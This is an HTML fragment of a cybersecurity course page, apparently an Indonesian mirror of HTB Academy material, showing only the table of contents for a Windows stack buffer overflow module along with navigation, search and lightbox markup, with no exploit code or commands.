+      <ol class="toc-list" id="toc-list"><li><a href="#section-1" data-toc-link="section-1"><span class="toc-num">01</span><span>Buffer Overflow</span></a><ol class="toc-sub"><li><a href="#section-1-h2-1" data-toc-link="section-1-h2-1">Buffer Overflows</a></li><li><a href="#section-1-h2-2" data-toc-link="section-1-h2-2">Stack Overflow</a></li><li><a href="#section-1-h2-3" data-toc-link="section-1-h2-3">Real-World Examples</a></li><li><a href="#section-1-h2-4" data-toc-link="section-1-h2-4">Stack Overflow Protections</a></li><li><a href="#section-1-h2-5" data-toc-link="section-1-h2-5">Why Learn Basic Stack Overflows?</a></li></ol></li><li><a href="#section-2" data-toc-link="section-2"><span class="toc-num">02</span><span>Debugging Windows Programs</span></a><ol class="toc-sub"><li><a href="#section-2-h2-1" data-toc-link="section-2-h2-1">Installation</a></li><li><a href="#section-2-h2-2" data-toc-link="section-2-h2-2">Debugging a Program</a></li><li><a href="#section-2-h2-3" data-toc-link="section-2-h2-3">Getting Help</a></li></ol></li><li><a href="#section-3" data-toc-link="section-3"><span class="toc-num">03</span><span>Fuzzing Parameters</span></a><ol class="toc-sub"><li><a href="#section-3-h2-1" data-toc-link="section-3-h2-1">Identifying Input Fields</a></li><li><a href="#section-3-h2-2" data-toc-link="section-3-h2-2">Fuzzing Text Fields</a></li><li><a href="#section-3-h2-3" data-toc-link="section-3-h2-3">Fuzzing Opened File</a></li></ol></li><li><a href="#section-4" data-toc-link="section-4"><span class="toc-num">04</span><span>Controlling EIP</span></a><ol class="toc-sub"><li><a href="#section-4-h2-1" data-toc-link="section-4-h2-1">EIP Offset</a></li><li><a href="#section-4-h2-2" data-toc-link="section-4-h2-2">Creating Unique Pattern</a></li><li><a href="#section-4-h2-3" data-toc-link="section-4-h2-3">Writing Our Exploit</a></li><li><a href="#section-4-h2-4" data-toc-link="section-4-h2-4">Calculating EIP Offset</a></li><li><a href="#section-4-h2-5" data-toc-link="section-4-h2-5">Controlling EIP</a></li></ol></li><li><a href="#section-5" data-toc-link="section-5"><span class="toc-num">05</span><span>Identifying Bad Characters</span></a><ol class="toc-sub"><li><a href="#section-5-h2-1" data-toc-link="section-5-h2-1">Generating All Characters</a></li><li><a href="#section-5-h2-2" data-toc-link="section-5-h2-2">Updating our exploit</a></li><li><a href="#section-5-h2-3" data-toc-link="section-5-h2-3">Comparing our Input</a></li><li><a href="#section-5-h2-4" data-toc-link="section-5-h2-4">Eliminating Bad Characters</a></li></ol></li><li><a href="#section-6" data-toc-link="section-6"><span class="toc-num">06</span><span>Finding a Return Instruction</span></a><ol class="toc-sub"><li><a href="#section-6-h2-1" data-toc-link="section-6-h2-1">Subverting Program Flow</a></li><li><a href="#section-6-h2-2" data-toc-link="section-6-h2-2">Jumping to Stack</a></li><li><a href="#section-6-h2-3" data-toc-link="section-6-h2-3">Using ESP Address</a></li><li><a href="#section-6-h2-4" data-toc-link="section-6-h2-4">Using JMP ESP</a></li><li><a href="#section-6-h2-5" data-toc-link="section-6-h2-5">Summary</a></li></ol></li><li><a href="#section-7" data-toc-link="section-7"><span class="toc-num">07</span><span>Jumping to Shellcode</span></a><ol class="toc-sub"><li><a href="#section-7-h2-1" data-toc-link="section-7-h2-1">Shellcode Generation</a></li><li><a href="#section-7-h2-2" data-toc-link="section-7-h2-2">The Final Payload</a></li><li><a href="#section-7-h2-3" data-toc-link="section-7-h2-3">Shellcode Padding</a></li><li><a href="#section-7-h2-4" data-toc-link="section-7-h2-4">Writing Payload to File</a></li><li><a href="#section-7-h2-5" data-toc-link="section-7-h2-5">Gaining Code Execution</a></li></ol></li><li><a href="#section-8" data-toc-link="section-8"><span class="toc-num">08</span><span>Remote Fuzzing</span></a><ol class="toc-sub"><li><a href="#section-8-h2-1" data-toc-link="section-8-h2-1">Debugging A Remote Program</a></li><li><a href="#section-8-h2-2" data-toc-link="section-8-h2-2">Fuzzing Remote Port</a></li><li><a href="#section-8-h2-3" data-toc-link="section-8-h2-3">Gradual Fuzzing</a></li></ol></li><li><a href="#section-9" data-toc-link="section-9"><span class="toc-num">09</span><span>Building a Remote Exploit</span></a><ol class="toc-sub"><li><a href="#section-9-h2-1" data-toc-link="section-9-h2-1">Controlling EIP</a></li><li><a href="#section-9-h2-2" data-toc-link="section-9-h2-2">Identifying Bad Characters</a></li><li><a href="#section-9-h2-3" data-toc-link="section-9-h2-3">Finding a Return Instruction</a></li><li><a href="#section-9-h2-4" data-toc-link="section-9-h2-4">Jumping to Shellcode</a></li></ol></li><li><a href="#section-10" data-toc-link="section-10"><span class="toc-num">10</span><span>Remote Exploitation</span></a><ol class="toc-sub"><li><a href="#section-10-h2-1" data-toc-link="section-10-h2-1">Reverse Shell Shellcode</a></li><li><a href="#section-10-h2-2" data-toc-link="section-10-h2-2">Remote Exploitation</a></li></ol></li><li><a href="#section-11" data-toc-link="section-11"><span class="toc-num">11</span><span>Skills Assessment</span></a></li></ol>
+    <div class="toc-foot"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 11v5"/><path d="M12 8h.01"/></svg> Daftar isi mengikuti posisi baca Anda.</span></div>
+  </aside>
+</div>
+
+<nav class="module-nav" aria-label="Navigasi modul">
+  <a class="module-nav-link prev" href="../stack-based-buffer-overflows-on-linux-x86/"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M19 12H5"/><path d="m11 18-6-6 6-6"/></svg> Sebelumnya</span><strong>Stack-Based Buffer Overflows on Linux x86</strong></a>
+  <a class="module-nav-link next" href="../supply-chain-attacks/"><span>Berikutnya <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></span><strong>Supply Chain Attacks</strong></a>
+</nav>
+    </main>
+    <footer class="site-footer">
+      <span>HTB Academy Library · arsip pembelajaran cybersecurity</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> Bookmark disimpan di browser ini</span>
+    </footer>
+  </div>
+</div>
+
+<div class="search-modal" id="search-modal" hidden>
+  <div class="search-backdrop" data-search-close></div>
+  <div class="search-panel" role="dialog" aria-modal="true" aria-labelledby="search-title">
+    <div class="search-head">
+      <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg>
+      <input id="search-input" type="search" placeholder="Cari modul, topik, atau isi materi…" autocomplete="off" spellcheck="false" aria-label="Cari modul, topik, atau isi materi">
+      <button class="icon-btn" type="button" data-search-close aria-label="Tutup pencarian"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    </div>
+    <div class="search-body" id="search-results">
+      <div class="search-hint"><span>Ketik minimal 2 karakter.</span><span><kbd>↑</kbd><kbd>↓</kbd> navigasi <kbd>Enter</kbd> buka</span></div>
+    </div>
+    <div class="search-foot">Pencarian mencakup seluruh modul dan judul bagian materi.</div>
+  </div>
+</div>
+
+<div class="lightbox" id="lightbox" hidden>
+  <div class="lightbox-backdrop" data-lightbox-close></div>
+  <figure class="lightbox-figure">
+    <button class="icon-btn lightbox-close" type="button" data-lightbox-close aria-label="Tutup gambar"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    <img id="lightbox-img" alt="">
+    <figcaption><span id="lightbox-caption"></span><a id="lightbox-download" href="#" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh gambar</a></figcaption>
+  </figure>
+</div>
+
+<script src="../../assets/js/catalog.js"></script>
+<script src="../../assets/js/app.js"></script>
+</body>
+</html>
